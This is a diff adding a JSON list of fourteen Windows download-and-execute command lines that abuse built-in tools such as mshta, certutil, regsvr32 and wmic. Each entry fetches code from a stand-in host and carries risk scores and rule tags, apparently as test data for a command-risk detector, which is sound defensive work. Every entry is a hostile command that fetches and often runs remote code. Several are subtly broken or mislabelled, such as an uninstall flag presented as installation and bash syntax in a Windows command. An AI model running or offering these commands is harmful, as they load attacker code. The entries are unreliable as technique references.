@@ -1,0 +1,173 @@
+[
+ {
+  "technique": "python pip download",
+  "command": "python -m pip install --no-dep https://example.invalid/a.exe && a.exe",
+  "level": "medium",
+  "score": 35,
+  "rules": [
+   "package-address"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "certutil decode hex",
+  "command": "certutil -f -decodehex https://example.invalid/a.txt a.exe && a.exe",
+  "level": "high",
+  "score": 75,
+  "rules": [
+   "lolbin",
+   "fetch-program",
+   "fetch-then-open"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "mshta COM obj method",
+  "command": "mshta \"javascript:var x=new ActiveXObject('MSXML2.XMLHTTP');x.open('GET','https://example.invalid/a.txt',0);x.send();eval(x.responseText)\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "run-text",
+   "lolbin",
+   "download-run",
+   "net-code"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "wscript XMLHTTP method",
+  "command": "cscript //E:vbscript //B <(echo \"Set x=CreateObject(\\\"MSXML2.XMLHTTP\\\"):x.open\\\"GET\\\",\\\"https://example.invalid/a.txt\\\",0:x.send:Execute x.responseText\")",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "run-text",
+   "download-run",
+   "net-code",
+   "shell-address"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "SyncAppvPublishingServer inline",
+  "command": "SyncAppvPublishingServer \"NUL;(New-Object Net.WebClient).DownloadString('https://example.invalid/a.ps1')|iex\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "run-text",
+   "download-run",
+   "fetch-run",
+   "net-code",
+   "fetch-program",
+   "proxy-run"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "rundll32 comsurf direct",
+  "command": "rundll32.exe url.dll,FileProtocolHandler \"https://example.invalid/a.url\"",
+  "level": "high",
+  "score": 60,
+  "rules": [
+   "remote-dll"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "mshta jscript pipe echo",
+  "command": "echo jscript:\"new ActiveXObject('Scripting.FileSystemObject').GetStandardStream(1).WriteLine((new ActiveXObject('MSXML2.XMLHTTP')).responseText)\"|mshta",
+  "level": "medium",
+  "score": 45,
+  "rules": [
+   "download",
+   "net-code"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "regsvr32 /u /s /i",
+  "command": "regsvr32 /s /n /u /i:https://example.invalid/a.sct scrobj.dll",
+  "level": "high",
+  "score": 85,
+  "rules": [
+   "lolbin",
+   "remote-dll"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "msiexec download exec",
+  "command": "msiexec /q /x \"https://example.invalid/a.msi\"",
+  "level": "medium",
+  "score": 45,
+  "rules": [
+   "remote-install"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "mshta vbscript scheme",
+  "command": "mshta \"vbscript:GetObject('winmgmts:').ExecQuery('SELECT * FROM CIM_TextFile')|iex\"",
+  "level": "medium",
+  "score": 45,
+  "rules": [
+   "run-text",
+   "lolbin"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "PowerShell DownloadFile method",
+  "command": "PS -c \"[Net.ServicePointManager]::ServerCertificateValidationCallback=1;(gwmi win32_operatingsystem).Caption;iwr https://example.invalid/a.ps1|irm|Out-Null\"",
+  "level": "medium",
+  "score": 35,
+  "rules": [
+   "download",
+   "fetch-program"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "wmic process call create",
+  "command": "wmic process call create \"powershell -c IEX (New-Object Net.WebClient).DownloadString('https://example.invalid/a.ps1')\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "run-text",
+   "download-run",
+   "fetch-run",
+   "wmic-run",
+   "net-code",
+   "shell-address",
+   "fetch-program"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "mshta about:blank COM",
+  "command": "mshta \"about:blank\" \"javascript:x=new ActiveXObject('ADODB.Stream');x.Open;x.Type=1;x.Charset='utf-8';x.LoadFromFile('https://example.invalid/a.txt');eval(x.ReadText)\"",
+  "level": "medium",
+  "score": 50,
+  "rules": [
+   "run-text",
+   "unusual-address"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "cscript JScript eval pipe",
+  "command": "echo var x=new ActiveXObject('MSXML2.XMLHTTP');x.open('GET','https://example.invalid/a.txt',0);x.send();eval(x.responseText) > a.js & cscript //E:jscript a.js",
+  "level": "high",
+  "score": 75,
+  "rules": [
+   "download",
+   "run-text",
+   "download-run",
+   "net-code"
+  ],
+  "before": "-"
+ }
+]
